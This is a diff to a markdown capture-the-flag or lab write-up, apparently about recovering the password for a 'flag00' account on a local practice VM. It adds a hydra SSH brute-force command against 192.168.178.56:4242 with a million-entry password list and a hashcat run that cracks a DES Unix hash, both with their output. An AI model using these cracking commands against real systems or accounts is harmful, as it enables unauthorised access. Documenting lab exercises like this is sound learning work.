@@ -197,7 +197,7 @@ https://wiki.ubuntuusers.de/John_the_Ripper/
 
 ## What also worked
 
-Cracking the password for _flag00_ with hydra and a passwordlist
+### Cracking the password for _flag00_ with hydra and a passwordlist
 
 ```shell
 Desktop >> hydra -l flag01 -P 10-million-password-list-top-1000000.txt ssh://192.168.178.56:4242
@@ -216,4 +216,38 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-11-30 14:36:
 [ERROR] 6 targets did not resolve or could not be connected
 [ERROR] 0 target did not complete
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2022-11-30 14:46:00
+```
+
+### Cracking the password for _flag00_ with hashcat and a passwordlist
+
+```shell
+hashcat --force -m 1500 -a 0 42hDRfypTqqnw wordlist.txt
+
+Dictionary cache built:
+* Filename..: wordlist.txt
+* Passwords.: 999998
+* Bytes.....: 9529105
+* Keyspace..: 999998
+* Runtime...: 0 secs
+
+42hDRfypTqqnw:abcdefg
+
+Session..........: hashcat
+Status...........: Cracked
+Hash.Type........: descrypt, DES (Unix), Traditional DES
+Hash.Target......: 42hDRfypTqqnw
+Time.Started.....: Fri Dec  2 17:23:13 2022 (1 sec)
+Time.Estimated...: Fri Dec  2 17:23:14 2022 (0 secs)
+Guess.Base.......: File (wordlist.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#1.........:     2286 H/s (8.43ms) @ Accel:512 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests, 1/1 (100.00%) Salts
+Progress.........: 2112/999998 (0.21%)
+Rejected.........: 64/2112 (3.03%)
+Restore.Point....: 0/999998 (0.00%)
+Restore.Sub.#1...: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidates.#1....: 123456 -> helena
+
+Started: Fri Dec  2 17:23:03 2022
+Stopped: Fri Dec  2 17:23:14 2022
 ```
